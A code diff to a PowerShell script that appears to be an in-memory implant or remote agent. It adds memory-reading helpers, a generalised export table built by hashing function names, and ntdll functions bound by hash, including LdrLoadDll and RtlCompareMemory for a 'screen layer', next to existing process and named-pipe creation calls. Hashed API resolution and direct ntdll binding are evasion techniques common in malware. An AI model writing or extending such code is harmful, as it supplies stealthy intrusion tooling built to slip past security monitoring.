@@ -53,6 +53,13 @@
     function MemRdU16([IntPtr]$p, [int]$off) { return ([int](@(CallStatic $marshal 'ReadInt16' @([IntPtr]$p, [int]$off))[0]) -band 65535) }
     function MemRd32([IntPtr]$p, [int]$off) { return [int](@(CallStatic $marshal 'ReadInt32' @([IntPtr]$p, [int]$off))[0]) }
     function MemRdPtr([IntPtr]$p, [int]$off) { return [IntPtr](@(CallStatic $marshal 'ReadIntPtr' @([IntPtr]$p, [int]$off))[0]) }
+    # ReadInt64 sign-extends, and a negative int64 will not cast to uint64: the bytes go round
+    # through a buffer instead.
+    function MemRdU64([IntPtr]$p, [int]$off) {
+        $b = New-Object 'byte[]' 8
+        MemRdBytes (PtrAdd $p $off) $b 8
+        return [uint64]([BitConverter]::ToUInt64($b, 0))
+    }
     # Two WriteByte calls: Marshal.WriteInt16 has (ptr, off, char) and (ptr, off, int)
     # overloads and the binder cannot pick between them for an int argument.
     function MemWr16([IntPtr]$p, [int]$off, [int]$v) {
@@ -140,7 +147,10 @@
     function Nc($d, [object[]]$a) { return $d.DynamicInvoke($a) }
 
     # ── exports ──
-    function Build-ExportTable([IntPtr]$mod) {
+    # Fills $table with the module's exports by name hash; without one, the agent's own table.
+    # A forwarded export (its entry point lies inside the export directory) is left out.
+    function Build-ExportTable([IntPtr]$mod, $table) {
+        if (-not $table) { $table = $exports }
         $lf = MemRd32 $mod 60
         $opt = PtrAdd $mod ($lf + 24)
         $eo = 112
@@ -173,7 +183,7 @@
             $ord = [int](RdU16 $buf ($oOff + $i2))
             $fr = RdU32 $buf ($fOff + ($ord * 4))
             if ($fr -ge $expRva -and $fr -lt $end) { continue }
-            $exports[[uint32]$hv] = PtrAdd $mod ([int]$fr)
+            $table[[uint32]$hv] = PtrAdd $mod ([int]$fr)
         }
     }
 
@@ -341,7 +351,8 @@
     #   gver RtlGetVersion · root RtlGetNtSystemRoot · exit RtlExitUserProcess ·
     #   npf NtCreateNamedPipeFile · cup NtCreateUserProcess · cpp RtlCreateProcessParametersEx ·
     #   dpp RtlDestroyProcessParameters · term NtTerminateProcess · dly NtDelayExecution ·
-    #   diom NtDeviceIoControlFile (unmanaged buffers) · resev NtResetEvent
+    #   diom NtDeviceIoControlFile (unmanaged buffers) · resev NtResetEvent ·
+    #   ldl LdrLoadDll · rcm RtlCompareMemory
     # ULONG parameters are 'u' (32-bit) everywhere: on x86 a 64-bit slot shifts every later
     # stack argument, which is invisible on x64 (register args) and fatal under WOW64.
     function Init-Ntbind {
@@ -381,4 +392,8 @@
         # keeps writing into them after the call returns)
         $K.diom = BindNt 827740188 'i|p,p,p,p,p,u,p,u,p,u'
         $K.resev = BindNt 3357670680 'i|p,p'
+        # the two the screen layer rides: a module the process has not loaded, and a byte
+        # compare that returns how many bytes matched (SIZE_T: pointer-wide)
+        $K.ldl = BindNt 63927311 'i|p,p,p,b'
+        $K.rcm = BindNt 3554396227 'p|p,p,p'
     }
